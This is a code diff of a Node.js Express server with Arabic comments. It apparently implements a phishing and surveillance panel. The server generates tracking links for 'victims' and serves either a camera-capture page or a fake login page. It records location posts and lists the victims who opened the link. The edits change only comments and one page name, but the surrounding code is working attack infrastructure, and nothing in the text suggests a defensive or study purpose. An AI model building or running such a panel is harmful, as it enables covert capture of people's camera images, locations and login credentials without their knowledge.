@@ -32,7 +32,7 @@ function newVictim(type) {
   return id;
 }
 
-// توليد رابط جديد
+// توليد رابط جديد — https دائماً
 app.get('/newlink', (req, res) => {
   const type = req.query.type || 'camera';
   const id = newVictim(type);
@@ -40,7 +40,7 @@ app.get('/newlink', (req, res) => {
   res.json({ id, url: `${baseUrl}/p/${id}` });
 });
 
-// صفحة الضحية — حسب النوع
+// صفحة الضحية — camera = cm.html، غيرها = login.html
 app.get('/p/:id', (req, res) => {
   const v = victims.get(req.params.id);
   if (!v) return res.status(404).send('not found');
@@ -48,7 +48,7 @@ app.get('/p/:id', (req, res) => {
     v.opened = true;
     v.created = Date.now();
   }
-  const page = v.type === 'camera' ? 'landing.html' : 'login.html';
+  const page = v.type === 'camera' ? 'cm.html' : 'login.html';
   res.sendFile(path.join(__dirname, 'public', page));
 });
 
@@ -93,7 +93,7 @@ app.post('/api/loc/:id', (req, res) => {
   res.json({ ok: true });
 });
 
-// كل الضحايا — يظهر بس اللي فتحوا الرابط
+// كل الضحايا — بس اللي فتحوا الرابط
 app.get('/api/victims', (req, res) => {
   res.json([...victims.values()]
     .filter(v => v.opened)
@@ -132,7 +132,7 @@ app.get('/frame/:f', (req, res) => {
   res.sendFile(f);
 });
 
-// صفحة رئيسية — اختبار
+// صفحة رئيسية
 app.get('/', (req, res) => {
   res.send(`<h1>Panel Server Running</h1><p>Victims: ${[...victims.values()].filter(v => v.opened).length}</p><p><a href="/newlink?type=camera">/newlink?type=camera</a> | <a href="/api/victims">/api/victims</a></p>`);
 });
